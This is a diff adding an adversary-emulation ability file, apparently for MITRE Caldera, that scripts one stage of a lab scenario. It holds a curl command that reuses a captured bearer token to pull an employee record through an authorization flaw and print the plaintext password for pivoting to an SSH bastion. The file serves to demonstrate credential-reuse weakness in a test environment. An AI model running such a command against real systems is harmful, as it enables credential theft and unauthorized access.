@@ -1,0 +1,36 @@
+- requirements:
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: corp.token
+      edge: ''
+      target: ''
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: corp.target_employee_id
+      edge: ''
+      target: ''
+  name: "BYOD Pivot - Leak bastion password"
+  description: >-
+    Same BOLA-exposed record also carries the employee's corporate
+    password in plaintext, reused for SSH on the bastion - the exact
+    credential-reuse weakness this stage is meant to demonstrate.
+  tactic: credential-access
+  technique_id: T1552
+  technique_name: Unsecured Credentials
+  executors:
+  - cleanup: []
+    timeout: 60
+    platform: linux
+    name: sh
+    payloads: []
+    parsers:
+    - module: plugins.stockpile.app.parsers.basic
+      parserconfigs:
+      - source: bastion.password
+        edge: ''
+        target: ''
+    command: >-
+      curl --noproxy "*" -s -H "Authorization: Bearer #{corp.token}"
+      http://api-server:5000/api/v1/employees/#{corp.target_employee_id}/records
+      | python3 -c "import json,sys; print(json.load(sys.stdin)['password'])"
+  id: 7456467a-b82f-469f-9be8-db1e438d5e25
